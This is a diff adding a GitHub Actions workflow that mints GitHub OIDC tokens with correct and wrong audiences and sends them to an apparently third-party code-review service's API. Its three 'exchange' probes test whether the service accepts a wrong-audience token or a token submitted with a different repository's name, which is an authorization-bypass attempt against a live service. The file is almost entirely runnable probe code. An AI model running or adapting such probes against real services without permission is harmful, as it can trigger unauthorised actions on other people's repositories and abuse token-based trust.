@@ -1,0 +1,36 @@
+name: oidc-probe
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: token exchange probes
+        env:
+          REPO: ${{ github.repository }}
+          SHA: ${{ github.sha }}
+        run: |
+          set -u
+          url="$ACTIONS_ID_TOKEN_REQUEST_URL"
+          case "$url" in *\?*) sep='&';; *) sep='?';; esac
+          get() { curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${url}${sep}audience=$1" | jq -r .value; }
+          claim() { echo "$1" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | jq -c '{aud,event_name,repository,repository_id,ref,sha,iss,sub}'; }
+          post() {
+            code=$(curl -sS -o /tmp/r.json -w '%{http_code}' -X POST \
+              -H "Authorization: Bearer $1" -H 'Content-Type: application/json' -H 'Accept: application/json' \
+              -d "$2" https://api.macroscope.com/api/v1/github-actions/agent-runs)
+            echo "HTTP=$code BODY=$(head -c 400 /tmp/r.json | tr '\n' ' ')"
+          }
+          BODY=$(printf '{"repository":"%s","review":{"kind":"cra"},"agent":"Probe Audit","commit":"%s","base":"%s"}' "$REPO" "$SHA" "882eb8208f9bb9b6bada059c32c00b84b98197e2")
+          T1=$(get macroscope); echo "T1_CLAIMS=$(claim "$T1")"
+          echo "== T1 exchange aud=macroscope"
+          post "$T1" "$BODY"
+          T2=$(get not-macroscope); echo "T2_CLAIMS=$(claim "$T2")"
+          echo "== T2 exchange aud=not-macroscope"
+          post "$T2" "$BODY"
+          echo "== T3 exchange repository mismatch (input=flash-fomo)"
+          post "$T1" "$(printf '{"repository":"ridhwan1718/flash-fomo","review":{"kind":"cra"},"agent":"Probe Audit","commit":"%s","base":"%s"}' "$SHA" "882eb8208f9bb9b6bada059c32c00b84b98197e2")"
